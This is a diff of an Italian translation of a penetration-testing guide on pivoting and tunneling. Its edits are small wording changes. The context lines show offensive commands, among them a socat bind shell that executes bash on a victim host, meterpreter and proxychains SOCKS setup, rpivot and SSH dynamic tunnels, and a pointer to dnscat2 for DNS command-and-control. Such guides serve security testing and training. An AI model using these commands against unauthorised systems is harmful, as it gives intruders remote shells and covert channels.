@@ -181,7 +181,7 @@ run #Proxy port 1080 by default
 echo "socks4 127.0.0.1 1080" > /etc/proxychains.conf #Proxychains
 ```
 
-Un altro metodo:
+Un altro modo:
 
 ```bash
 background #meterpreter session
@@ -461,7 +461,7 @@ victim> python client.py --server-ip <rpivot_server_ip> --server-port 9999 --ntl
 
 Socat combina tipi di indirizzo come `TCP-LISTEN`, `EXEC`, `SOCKS4A`, `OPENSSL` e `PROXY`; gli esempi seguenti combinano questi endpoint documentati.<sup>[[21]](#references)</sup>
 
-### <span class="translation-source-anchor" id="bind-shell"></span>Shell in ascolto
+### <span class="translation-source-anchor" id="bind-shell"></span>Shell bind
 
 ```bash
 victim> socat TCP-LISTEN:1337,reuseaddr,fork EXEC:bash,pty,stderr,setsid,sigint,sane
@@ -672,7 +672,7 @@ ssh <user>@1.1.1.2 -C -c blowfish-cbc,arcfour -o CompressionLevel=9 -D 1080
 
 ### DNSCat2
 
-[**Scaricalo da qui**](https://github.com/iagox86/dnscat2).
+[**Scaricalo qui**](https://github.com/iagox86/dnscat2).
 
 Dnscat2 stabilisce un canale di comando e controllo crittografato tramite DNS; i comandi del server e del client riportati di seguito seguono l’uso documentato.<sup>[[32]](#references)</sup>
 
